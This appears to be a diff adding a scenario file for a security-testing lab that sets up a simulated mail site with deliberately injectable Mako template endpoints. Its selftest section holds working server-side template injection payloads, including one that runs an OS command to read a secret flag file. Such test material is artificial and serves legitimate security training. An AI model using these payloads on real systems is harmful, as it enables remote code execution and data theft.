@@ -1,0 +1,35 @@
+# yaml-language-server: $schema=https://cyphernova1337.github.io/Touchstone/schema/scenario-1.json
+format: 1
+
+id: ssti/mako
+track: ssti
+title: "Mako templates, with and without errors on the page."
+description: >
+  The invoice note and the signature page paste their input into Mako
+  templates; one shows a generic error page when rendering fails and one
+  hides errors entirely. The footer page passes its input as an escaped
+  variable.
+seed: 30102
+world:
+  site: {name: Lumen Mail}
+  zones:
+    - name: mail.test
+      records:
+        - {name: mail, type: A, value: "@mail"}
+  resolvers:
+    - {name: honest, ip: 10.77.0.2}
+  hosts:
+    - name: mail
+      ip: 10.77.0.20
+      role: ssti
+      hostname: mail.mail.test
+      endpoints:
+        - {path: "/invoice", param: "note", value: "thanks", engine: "mako", template: "<p>Note: {}</p>", errors: "generic"}
+        - {path: "/signature", param: "sig", value: "Ava", engine: "mako", template: "<p>-- <br>{}</p>", errors: "none"}
+        - {path: "/footer", param: "text", value: "thanks", engine: "mako", template: "<footer>{}</footer>", errors: "generic", safe: true}
+input:
+  domain: mail.test
+selftest:
+  - {url: "http://mail.mail.test/invoice?note=%24%7B7*7%7D", via: "mail", contains: "Note: 49"}
+  - {url: "http://mail.mail.test/signature?sig=%24%7B__import__('os').popen('cat%20/app/secret/flag').read()%7D", via: "mail", contains: "TS{"}
+  - {url: "http://mail.mail.test/footer?text=%24%7B7*7%7D", via: "mail", contains: "${7*7}"}
